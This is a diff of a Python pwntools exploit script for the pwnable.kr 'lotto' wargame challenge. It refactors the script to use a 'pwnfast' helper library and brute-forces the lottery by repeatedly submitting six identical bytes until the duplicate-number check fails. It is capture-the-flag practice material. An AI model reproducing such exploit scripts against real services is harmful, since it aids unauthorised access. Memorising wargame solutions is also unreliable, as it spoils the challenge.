@@ -1,37 +1,42 @@
 import argparse
+import sys, os
+sys.path.append(os.environ.get('PWNFAST_PATH'))
 from pwn import *
+from pwnfast import *
 
 _p = argparse.ArgumentParser()
 _p.add_argument('-d', action="store_true")
 _p.add_argument('-r', action="store_true")
+_p.add_argument('-s', action="store_true")
 args = _p.parse_args()
 
-context.terminal = ['tmux', 'splitw', '-v', '-p', '90']
-
 PROG = './lotto'
-elf = ELF(PROG)
-gdb_script = ''
+host, port = 'pwnable.kr', 2222
 
 def start():
     if args.r:
-        _ssh = ssh(PROG[2:], 'pwnable.kr', 2222, 'guest')
-        return _ssh.process(PROG)
-    elif args.d:
-        return gdb.debug(PROG, gdb_script)
+        return PwnRemote(PROG, host, port)
+    elif args.s:
+        return PwnSsh(PROG, 'lotto', host, port, 'guest')
     else:
-        return process(PROG)
+        return PwnLocal(PROG, args.d)
+
 
 ### ------------------ EXPLOIT ------------------ ###
 
 r = start()
+flag = None
 
+# Exploit is in the nested for loop - the chances to get a match are much higher
 while True:
-    r.sendlineafter(b'Exit\n', b'1')
-    r.sendafter(b'bytes : ', b'\x05' * 6)
-    r.readline()
-    l = r.readline()
-    print(l)
-    if b'bad' not in l:
-        exit()
+    r.ru(b'Exit\n')
+    r.sl(b'1')
+    r.sl(b'\x01' * 6)
+    r.rl()
+    flag = r.rl()
+    if b'bad' not in flag:
+        break
 
-# sorry mom... I FORGOT to check duplicate numbers... :(
+print(flag)
+
+r.interactive()
